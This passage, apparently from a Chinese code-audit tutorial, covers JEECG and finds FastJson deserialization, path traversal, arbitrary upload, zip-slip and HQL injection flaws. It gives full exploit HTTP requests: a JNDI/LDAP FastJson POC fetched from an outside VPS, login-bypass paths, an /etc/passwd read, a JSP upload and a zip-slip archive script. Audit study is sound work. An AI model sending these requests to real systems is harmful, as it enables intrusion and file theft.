+Cookie: JSESSIONID=3F1BD83D288CF90966EB6066B84C67FC
+Connection: close</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675309349967-637dc833-7f2f-4dd7-88b4-29cc6e0ba081.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="0x034-fastjson反序列化">0x03.4 FastJson反序列化<a class="anchor" href="#0x034-fastjson反序列化" aria-hidden="true">#</a></h2>
+<h3 id="0x0341-漏洞挖掘">0x03.4.1 漏洞挖掘<a class="anchor" href="#0x0341-漏洞挖掘" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">打开: ./jeecg/pom.xml
+发现有引入FastJson这个第三方组件
+
+注意:
+实战中可以直接去该项目的lib目录,查看是否有引入这个jar包即可
+jar包名称: fastjson-x.x.x.jar</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679277215247-65682997-518d-48fd-aea5-753680404c73.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675322232071-736a891b-c601-4517-8fd0-543ee5bbe035.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">fastjson-1.2.31这个版本有反序列化漏洞
+固定搜索: JSON.parseObject 与 JSONObject.parseObject
+然后查看是否外部可控,如果可控那就有反序列化漏洞</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如下图,一共有六处调用,就从这个HttpRequest.java入手了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675323711305-f3417a4c-5080-496d-9710-a15dd4d8235a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/core/util/HttpRequest.java
+进入HttpRequest.java以后搜索JSONObject.parseObject就行
+然后查看JSONObject.parseObject()方法的输入是否外部可控就行
+如下图通过搜索发现共有两个方法,分别是sendGet()与sendPost(),并且都外部可控</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675324992596-e62d0a18-8f80-4d0c-b26b-444c9a1ecc92.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675325088121-5f21f94b-6eca-4d31-a740-b791fedeaa95.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">然后在通过搜索功能查看一下谁调用了HttpRequest类的sendGet()或是sendPost()方法
+接着判断一下url是否外部可控,如果外部可控,那就说明可以通过FastJson组件进行反序列化漏洞
+
+搜索: HttpRequest.sendGet 或 HttpRequest.sendPost
+这里就简单点搜索: HttpRequest.send
+
+如下图发现共四处调用,这里就只分析JeecgFormDemoController.java这个文件了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675477348377-b7720a5f-8588-4041-ad4f-0c3ca770401c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/com/jeecg/demo/controller/JeecgFormDemoController.java
+漏洞方法: testInterface
+漏洞参数: request.getParameter(&quot;serverUrl&quot;)</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675326621919-b8f88b43-42c6-4ddb-8f61-41de3aad33e8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">触发过程:
+JeecgFormDemoController.interfaceTest()
+    HttpRequest.sendGet()
+        JSONObject.parseObject()</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">漏洞利用要解决的问题:
+问题一:
+spring-mvc.xml中RestAuthTokenInterceptor与AuthInterceptor拦截器规定了
+除了excludeUrls与excludeContainUrls里面的路由不需要登录,其它的路由默认都是要登录的
+解决方案:
+利用 “Druid未授权访问绕过登录” 或是 “toLogin.do/../” 或是 “rest/tokens/../../” 绕过登录
+
+问题二:
+需要在外网准备一个1.txt,里面存放着FastJson的POC
+POC:
+{
+    &quot;name&quot;: {
+        &quot;@type&quot;: &quot;java.lang.Class&quot;,
+        &quot;val&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;
+    },
+    &quot;x&quot;: {
+        &quot;@type&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;,
+        &quot;dataSourceName&quot;: &quot;ldap://jndi-url/xxx&quot;,
+        &quot;autoCommit&quot;: true
+    }
+}
+
+最终构造出来的漏洞数据包:
+GET /jeecg_war/rest/tokens/../../jeecgFormDemoController.do?interfaceTest&amp;serverUrl=http://vps-ip/1.txt&amp;requestMethod=GET HTTP/1.1
+Host: 127.0.0.1:8088
+Cache-Control: max-age=0
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Connection: close</code></pre></figure>
+<h3 id="0x0342-漏洞测试">0x03.4.2 漏洞测试<a class="anchor" href="#0x0342-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">这里就不具体利用了,只通过DNSLOG证明存在FastJson反序列化漏洞
+
+如果对JNDI的攻击利用还不理解的可以访问如下文章,进行学习
+文章路径: Java安全慢游记-&gt;Java 安全基础-&gt;Java JNDI-&gt;Java JNDI的攻击利用-浅谈
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/hkeg5q</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">第一步:
+通过http://dnslog.cn/获取一个临时的DNSLOG域名</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675330451202-b93e49ae-6eab-4dfc-ad59-b8ede8396712.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">第二步:
+制作恶意外网恶意文件:
+外网vps-ip: 192.168.24.134
+外网开放端口: 80
+恶意文件: 1.txt
+1.txt内容:
+{
+    &quot;name&quot;: {
+        &quot;@type&quot;: &quot;java.lang.Class&quot;,
+        &quot;val&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;
+    },
+    &quot;x&quot;: {
+        &quot;@type&quot;: &quot;com.sun.rowset.JdbcRowSetImpl&quot;,
+        &quot;dataSourceName&quot;: &quot;ldap://test123.xy8225.dnslog.cn/xxx&quot;,
+        &quot;autoCommit&quot;: true
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675330534869-c39ae5b0-73fe-43dc-9451-a4703b8a7e91.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">第三步-测试FastJson漏洞:
+GET /jeecg_war/rest/tokens/../../jeecgFormDemoController.do?interfaceTest&amp;serverUrl=http://192.168.24.134/1.txt&amp;requestMethod=GET HTTP/1.1
+Host: 127.0.0.1:8088
+Cache-Control: max-age=0
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Connection: close</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675330701536-496611cb-e0a0-4435-80ea-d8f4009a08a8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675330759860-7c45b0c9-0b10-4866-b278-455e4b31f8e1.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="0x04-快速审计">0x04 快速审计<a class="anchor" href="#0x04-快速审计" aria-hidden="true">#</a></h1>
+<h2 id="0x041-概述">0x04.1 概述<a class="anchor" href="#0x041-概述" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">在代码审计时,很多时候是可以有一定套路的
+
+常规审计方式: 各种配置文件加代码一行行的看,边看边挖
+缺点: 审计的比较慢,花费时间较长
+优点: 容易挖掘隐藏较深的漏洞(例如:配合历史框架漏洞+业务小问题,组合成rce)
+
+快速审计方式: 搜索污点跟踪类/方法,然后判断是否有过滤,是否外部可控
+缺点: 容易漏掉需要细节才能挖到的漏洞
+优点: 审计比较快,容易挖掘出一些明面上的漏洞
+
+这两种方法的选择就看自己了
+作者一般都是先对这套源码进行信息收集,然后在进行下一步
+如果是成熟的开源代码(常打补丁的)就各种配置文件加代码配合补丁一行行的看
+如果是非开源代码的那就搜索污点跟踪类/方法,尝试进行快速的代码审计</code></pre></figure>
+<h2 id="0x042-注意项">0x04.2 注意项<a class="anchor" href="#0x042-注意项" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">注意项:
+spring-mvc.xml中RestAuthTokenInterceptor与AuthInterceptor拦截器规定了
+除了excludeUrls与excludeContainUrls里面的路由不需要登录,其它的路由默认都是要登录的
+
+解决方案:
+利用 “Druid未授权访问绕过登录” 或是 “toLogin.do/../” 或是 “rest/tokens/../../” 绕过登录</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">在前期的时候,可以通过,搜索污点跟踪类/方法,快速找出明面上的漏洞
+
+可以访问如下文章,学习常见的污点跟踪类/方法(本文中用到的):
+
+文章路径: Java安全慢游记-&gt;Java Web常见漏洞-&gt;常见漏洞-&gt;任意文件读/写/删除/复制/移动/遍历
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/rlgg9s
+
+文章路径: Java安全慢游记-&gt;Java Web常见漏洞-&gt;常见漏洞-&gt;Zip解压问题
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/bliue3
+
+文章路径: Java安全慢游记-&gt;Java Web常见漏洞-&gt;常见漏洞-&gt;SQL注入
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/fv8gn5</code></pre></figure>
+<h2 id="0x043-任意文件下载jar包里的">0x04.3 任意文件下载(jar包里的)<a class="anchor" href="#0x043-任意文件下载jar包里的" aria-hidden="true">#</a></h2>
+<h3 id="0x0431-漏洞挖掘">0x04.3.1 漏洞挖掘<a class="anchor" href="#0x0431-漏洞挖掘" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: new FileInputStream(
+可以看到一共有二十一处匹配,涉及十六个文件
+这里就只分析ImController.java这个在包里面的文件了
+这里通过下图的标记可以得出ImController.java在jeecg-p3-biz-chat-1.0.5.jar中</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675406222278-472a7def-b18f-4722-9aa5-cf8a7b7253dc.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">可以根据包名去Libraries(外部库)里面找到jeecg-p3-biz-chat-1.0.5.jar里面的ImController.java
+文件路径: ./Libraries(外部库)路径/jeecg-p3-biz-chat-1.0.5.jar!/com/jeecg/chat/web/ImController.class
+漏洞方法: getImgByurl
+漏洞参数: request.getParameter(&quot;dbPath&quot;)</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675407682956-d6b51bc5-f1df-4413-bad1-e34b9ee25a04.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">看的出来没有过滤直接利用就行</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675407970578-6e6d063e-4c4c-4faa-b268-a8e0d540e408.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">打开: ./jeecg/src/main/resources/spring-mvc.xml
+搜索: chat/imController/showOrDownByurl
+可以明确看得到,在不需要登录的路由里面它,所以这个接口无需登录就可以访问</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675415037773-70e6ad48-2683-4489-83e1-e3d0428602d9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0432-漏洞测试">0x04.3.2 漏洞测试<a class="anchor" href="#0x0432-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">漏洞数据包:
+GET /jeecg_war/chat/imController/showOrDownByurl.do?dbPath=/../../../../../../../../etc/passwd HTTP/1.1
+Accept: */*
+Host: 127.0.0.1:8088
+Accept-Encoding: gzip, deflate
+Connection: close</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675414036865-48c64e2d-9304-42b5-9d8c-25901d36818d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="0x044-任意文件上传源码里的">0x04.4 任意文件上传(源码里的)<a class="anchor" href="#0x044-任意文件上传源码里的" aria-hidden="true">#</a></h2>
+<h3 id="0x0441-漏洞挖掘">0x04.4.1 漏洞挖掘<a class="anchor" href="#0x0441-漏洞挖掘" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: FileCopyUtils.copy(
+可以看到一共有十五处匹配,涉及十个文件
+这里就只分析CgUploadController.java这个文件了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675415723865-72d44ff1-11ac-4583-acb3-05938e69bfb8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/web/cgform/controller/upload/CgUploadController.java
+问题方法: write2Disk
+所以寻找一下谁调用了这个方法,然后查看是否有过滤就可以了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675415952809-5e91e794-383b-4329-aacc-376c38ebe9a2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/web/cgform/controller/upload/CgUploadController.java
+问题方法: ajaxSaveFile
+问题参数: request.getFileMap()
+
+很明显没有过滤,所以是个很传统的任意文件上传漏洞</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675416462379-0562d2f1-22cc-4d47-b177-4f5ec4c9a1b2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0442-漏洞测试">0x04.4.2 漏洞测试<a class="anchor" href="#0x0442-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">漏洞数据包:
+POST /jeecg_war/toLogin.do/../cgUploadController.do?ajaxSaveFile HTTP/1.1
+Accept: */*
+Host: 127.0.0.1:8088
+Accept-Encoding: gzip, deflate
+Connection: close
+Content-Type: multipart/form-data; boundary=--------------------------668428202690761213939413
+Content-Length: 230
+
+----------------------------668428202690761213939413
+Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;111.jsp&quot;
+Content-Type: image/png
+
+&lt;% out.println(&quot;test123&quot;);%&gt;
+----------------------------668428202690761213939413--</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675416650063-5a571043-26f0-42fa-9b0f-1ad82d007c70.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675416672369-8952c4aa-f09b-47f9-b34a-90f5822a4d33.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="0x045-zip解压问题源码里的">0x04.5 Zip解压问题(源码里的)<a class="anchor" href="#0x045-zip解压问题源码里的" aria-hidden="true">#</a></h2>
+<h3 id="0x0451-漏洞挖掘">0x04.5.1 漏洞挖掘<a class="anchor" href="#0x0451-漏洞挖掘" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: org.apache.tools.zip.ZipEntry
+可以看到一共有两处匹配,涉及两个文件
+这里就只分析MigrateForm.java这个文件了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675417618177-6eed6125-310e-41bb-b77f-762f63757dbc.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/web/cgform/service/migrate/MigrateForm.java
+问题方法: unzip
+通过查看这个方法的代码,它没有对文件内容做限制
+寻找一下谁调用了这个方法,然后解压的zip是否外部可控即可</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675419459812-41f4a3b7-92ef-4418-922c-4eec2a73f891.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: MigrateForm.unzip
+可以看到一共有一处匹配,涉及一个文件
+跟进这个CgformSqlController.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675419630433-f48d4a23-1d99-49ec-86c2-8faeeee89616.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/web/cgform/controller/build/CgformSqlController.java
+问题方法: doMigrateIn
+问题参数: Map&lt;String, MultipartFile&gt; fileMap = multipartRequest.getFileMap();
+
+也没有做过滤,所以可以利用Zip解压功能将文件解压到任意地方</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675420286952-4fe6e2c5-53cc-43b0-a31f-c310e6685f30.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0452-恶意压缩包制作">0x04.5.2 恶意压缩包制作<a class="anchor" href="#0x0452-恶意压缩包制作" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">先准备两个文件,等一下需要使用它压缩进入恶意压缩包
+文件名: 1.jsp 内容: &lt;% out.println(&quot;111111&quot;);%&gt;
+文件名: 2.jsp 内容: &lt;% out.println(&quot;222222&quot;);%&gt;</code></pre></figure>
+<figure class="code-block" data-lang="python"><figcaption><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-python"># 版本: Python 3.8.2
+# python文件名: 1.py
+# 执行命令: python3 1.py
+# 执行完毕以后该文件的根目录就会生成一个test.zip
+import zipfile
+zf = zipfile.ZipFile(&#x27;test.zip&#x27;, &#x27;w&#x27;)
+
+fname1 = &#x27;1.jsp&#x27;
+zf.write(fname1, &#x27;../../1.jsp&#x27;)
+
+fname2 = &quot;2.jsp&quot;
+zf.write(fname2, &#x27;2.jsp&#x27;)
+
+print(&quot;ok&quot;)</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675420963149-f54de681-63c1-4ea2-ae83-0ae5fe7c61ef.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0453-漏洞测试">0x04.5.3 漏洞测试<a class="anchor" href="#0x0453-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">漏洞数据包
+POST /jeecg_war/toLogin.do/../cgformSqlController.do?doMigrateIn HTTP/1.1
+Accept: */*
+Host: 127.0.0.1:8088
+Accept-Encoding: gzip, deflate
+Connection: close
+Content-Type: multipart/form-data; boundary=--------------------------368326910144706987879026
+Content-Length: 210
+
+----------------------------368326910144706987879026
+Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;test.zip&quot;
+Content-Type: image/png
+
+ZipData
+----------------------------368326910144706987879026--</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675421054502-964b1600-3040-42c0-8ac9-c4d33b031769.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675421100390-26dcfd5c-3af9-48ed-bef3-c6ab53fb6fc0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675421298832-9414ee93-bc47-4819-a8c6-35aa0240f17d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675421356838-709b8dcb-d87f-4d73-a7f6-5af2377381ea.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1675421365522-94c4a4b1-0a12-4eaa-9cbd-a2ec64b898c4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="0x046-sql注入-hibernate-hql">0x04.6 SQL注入-Hibernate-HQL<a class="anchor" href="#0x046-sql注入-hibernate-hql" aria-hidden="true">#</a></h2>
+<h3 id="0x0461-概述">0x04.6.1 概述<a class="anchor" href="#0x0461-概述" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">挖掘SQL注入漏洞的话,可以先确定该系统使用什么ORM框架对数据库进行操作
+ORM是Object Relational Mapping的缩写,翻译为“对象关系映射”框架
+确定ORM框架以后就可以通过污点跟踪类/方法快速挖掘到SQL注入漏洞了</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">打开: ./jeecg/pom.xml
+发现有引入hibernate这个第三方组件ORM框架
+
+注意:
+实战中正常情况下是没有pom.xml这个文件的,直接去该项目的lib目录,查看是否有引入这个jar包即可
+jar包名称: hibernate-core-x.x.x.x.jar</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">这里提供两个漏洞挖掘思路,可以看看那个适合自己,以后使用那个思路进行挖掘就行</code></pre></figure>
+<h3 id="0x0462-漏洞挖掘思路一">0x04.6.2 漏洞挖掘思路一<a class="anchor" href="#0x0462-漏洞挖掘思路一" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: org.hibernate.Session;
+可以看到一共有六处匹配,涉及六个文件
+跟进GenericBaseCommonDao.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679281418375-2836cbc6-8f90-4d1b-95de-196221d1266a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/core/common/dao/impl/GenericBaseCommonDao.java
+问题方法: findHql
+通过查看这个方法的代码,发现它调用了createQuery(...)
+而这个createQuery(...)方法,如果是字符串拼接并且外部可控的话,那么就会产生SQL注入漏洞
+
+但是因为该类使用了abstract关键字所以它是一个抽象类
+所以下一步就是查看那个类使用extends关键字,进行继承</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679281671144-f0104e08-d05e-44e4-b302-3c236a017815.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679279439899-5c7c0755-3346-4ba4-91f6-0f00f86727e3.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: extends GenericBaseCommonDao
+文件路径: ./jeecg/src/main/java/org/jeecgframework/core/common/dao/impl/CommonDao.java
+可以发现CommonDao.java继承了GenericBaseCommonDao.java
+继续搜索查看谁使用了CommonDao.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679281783417-7831c3ae-c664-4c40-8d0c-232036216909.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: CommonDao;
+可以看到一共超过八处匹配,涉及五个文件
+这里就只分析CommonServiceImpl.java这个文件了,因为这个名字一看就感觉很通用</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/core/common/service/impl/CommonServiceImpl.java
+这个CommonServiceImpl.java中的setCommonDao()方法使用了@Resource注解,进行了自动赋值
+继续搜索查看谁使用了CommonServiceImpl.java</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如果不懂@Resource注解作用的话,可以通过下面的文章进行学习
+文章路径: Java Web基础-&gt;Spring-&gt;Spring 基于注解的配置,里面的“@Resource”章节
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/ibw19z</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679288491353-036d4473-f01c-4166-8b38-06e53fb3dea9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: extends CommonServiceImpl
+可以看到一共有四十八处匹配,涉及四十八个文件
+也就是说所有继承了CommonServiceImpl.java的子类,并且调用了findHql()方法的代码,就有可能有注入
+
+简单的说,全局搜索一下findHql()方法,只要是字符串拼接并且外部可控就可能有注入</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679283744437-be60473d-c347-48a1-bf82-d7f1032d4e75.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">为了流程的完整性,这里继续向上跟进,找一个CommonServiceImpl的子类,走完全程
+比如: SystemServiceImpl.java
+
+文件路径: ./jeecg/src/main/java/org/jeecgframework/web/system/service/impl/SystemServiceImpl.java
+SystemServiceImpl.java使用了@Service注解,所以搜索谁使用了systemService即可</code></pre></figure>
